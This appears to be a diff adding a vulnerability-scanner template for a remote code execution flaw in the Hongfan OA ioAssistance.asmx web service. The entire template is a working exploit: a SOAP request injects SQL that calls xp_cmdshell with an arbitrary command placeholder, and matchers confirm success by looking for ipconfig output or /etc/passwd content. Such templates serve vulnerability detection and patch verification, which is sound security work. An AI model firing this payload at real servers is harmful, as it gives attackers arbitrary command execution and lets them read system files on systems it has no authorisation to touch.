@@ -1,0 +1,32 @@
+id: hongfan-ioffice-rce
+info:
+  name: Hongfan OA ioAssistance.asmx - Remote Code Execution
+  severity: high
+  tags:
+  - hongfan
+  - oa
+  - sqli
+  - vuln
+requests:
+- raw:
+  - "POST /ioffice/prg/set/wss/ioAssistance.asmx HTTP/1.1\nHost: {{Hostname}}\nContent-Type: text/xml; charset=utf-8\n\n<?xml\
+    \ version=\"1.0\" encoding=\"utf-8\"?>\n<soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"\
+    http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <soap:Body>\n    <GetLoginedEmpNoReadedInf\
+    \ xmlns=\"http://tempuri.org/\">\n      <sql>exec master.dbo.xp_cmdshell '{{command}}'</sql>\n    </GetLoginedEmpNoReadedInf>\n\
+    \  </soap:Body>\n</soap:Envelope>\n"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - Windows IP
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/xml
+  - type: status
+    status:
+    - 200
